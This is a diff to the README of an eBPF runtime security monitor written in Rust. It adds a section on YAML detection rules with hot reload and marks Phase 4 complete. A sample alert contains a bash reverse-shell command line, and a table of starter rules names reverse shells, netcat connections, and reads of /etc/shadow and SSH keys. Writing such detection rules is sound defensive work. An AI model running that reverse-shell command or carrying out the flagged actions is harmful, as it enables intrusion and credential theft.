@@ -12,10 +12,11 @@ activity as it happens, and streams it to a Rust agent with very low overhead. I
 spirit to [Falco](https://falco.org/) and [Tetragon](https://tetragon.io/), built from scratch
 to show how such tools work.
 
-> **Status: Phase 3 of 8.** Process executions and exits, opens of sensitive files (filtered
+> **Status: Phase 4 of 8.** Process executions and exits, opens of sensitive files (filtered
 > inside the kernel) and outbound TCP connections are captured, enriched with the process
-> tree, user, command line and container ID, and printed as JSON lines. Detection rules and
-> the dashboard are on the [roadmap](#roadmap).
+> tree, user, command line and container ID, checked against hot-reloaded YAML
+> [detection rules](#detection-rules), and printed as JSON lines. Metrics, streaming and the
+> dashboard are on the [roadmap](#roadmap).
 
 ```console
 $ sudo ./target/release/ironsight
@@ -31,6 +32,7 @@ $ sudo ./target/release/ironsight
 - [How it works](#how-it-works)
 - [Quick start](#quick-start)
 - [Event format](#event-format)
+- [Detection rules](#detection-rules)
 - [Design decisions](#design-decisions)
 - [Project layout](#project-layout)
 - [Development workflow](#development-workflow)
@@ -143,6 +145,52 @@ Plus, per type:
 PIDs are reported **as seen from the agent's PID namespace**, so they match `ps` and `/proc`
 wherever the agent runs (host, container, WSL2).
 
+## Detection rules
+
+Rules live in [`rules/default.yaml`](rules/default.yaml). A rule fires when the event type
+matches and **every** condition holds; when it does, the agent prints an alert line (and logs
+it to stderr):
+
+```yaml
+- name: shell_spawned_by_web_server
+  description: A web server started a shell. Typical of a web shell or remote code execution.
+  severity: high            # low | medium | high | critical
+  event: exec               # exec | exit | open | connect
+  match:
+    - field: process.name
+      in: [sh, bash, dash, zsh, ksh, ash]
+    - field: parent.name
+      in: [nginx, apache2, httpd, node, php-fpm]
+```
+
+```json
+{"type":"alert","rule":"reverse_shell","severity":"critical","description":"A shell made an outbound network connection, ...","event":{"type":"connect","net":{"daddr":"127.0.0.1","dport":9001,...},"process":{"name":"bash","cmdline":"bash -c bash -i >& /dev/tcp/127.0.0.1/9001 0>&1",...},"ancestors":[...]}}
+```
+
+- **Operators** (each takes a list): `in`, `not_in`, `starts_with`, `contains`.
+- **Fields:** `process.{name,exe,cmdline,user,uid,container_id}`, `parent.{name,exe}`,
+  `ancestors.{name,exe}` (true if *any* ancestor matches), `file.{path,write}` (open),
+  `net.{daddr,dport,established}` (connect).
+- **Validated on load:** unknown fields or operators, duplicate names, and fields that don't
+  exist on the rule's event type (e.g. `file.path` in an `exec` rule) are errors.
+- **Hot reload:** the file is checked every 2 s. A broken edit is logged and the previous
+  rules stay active, so a typo never leaves the host unprotected.
+
+| Starter rule | Fires on |
+|--------------|----------|
+| `shell_spawned_by_web_server` | a shell whose parent is nginx, apache, httpd, node or php-fpm |
+| `reverse_shell` | a shell making an outbound TCP connection |
+| `netcat_connection` | nc / ncat / netcat / socat making an outbound connection |
+| `shadow_file_read` | `/etc/shadow` or `/etc/gshadow` opened by anything but login/account tools |
+| `account_file_modified` | `/etc/passwd`, `/etc/shadow` or `/etc/sudoers*` opened for writing outside admin tools |
+| `ssh_key_access` | a file under `.ssh/` opened by anything but ssh tools |
+| `exec_from_tmp` | a program run from `/tmp`, `/var/tmp` or `/dev/shm` |
+| `crypto_miner_port` | a connection to a common mining-pool (stratum) port |
+
+The matcher has property-based tests ([proptest](https://github.com/proptest-rs/proptest)):
+`not_in` is always the negation of `in`, a rule is exactly the AND of its conditions,
+`ancestors.*` matches iff some ancestor does, and the parser never panics on arbitrary input.
+
 ## Design decisions
 
 | Decision | Why | Trade-off |
@@ -224,7 +272,7 @@ everything (no `cargo xtask` needed).
 - [x] **Phase 1:** process exec events with parent PID, through a ring buffer, as JSON
 - [x] **Phase 2:** sensitive file opens (filtered in-kernel) and outbound TCP connections
 - [x] **Phase 3:** enrichment: process tree, user, command line, container ID
-- [ ] **Phase 4:** YAML detection rules with hot reload and property-based tests
+- [x] **Phase 4:** YAML detection rules with hot reload and property-based tests
 - [ ] **Phase 5:** JSON-lines log, Prometheus metrics, WebSocket stream
 - [ ] **Phase 6:** React dashboard: live feed, alerts, process tree, events/sec chart
 - [ ] **Phase 7:** benchmarks: max events/sec, CPU and memory overhead, in-kernel filtering on vs off
